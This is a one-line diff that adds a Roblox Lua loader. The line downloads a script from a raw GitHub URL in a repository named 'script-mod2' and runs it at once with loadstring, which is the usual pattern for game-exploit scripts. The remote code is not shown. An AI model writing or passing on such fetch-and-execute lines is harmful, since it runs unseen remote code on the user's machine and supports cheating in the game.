@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://raw.githubusercontent.com/hoang-028riu/script-mod2/refs/heads/main/x%C3%B3a%20%C4%91%E1%BB%93"))()
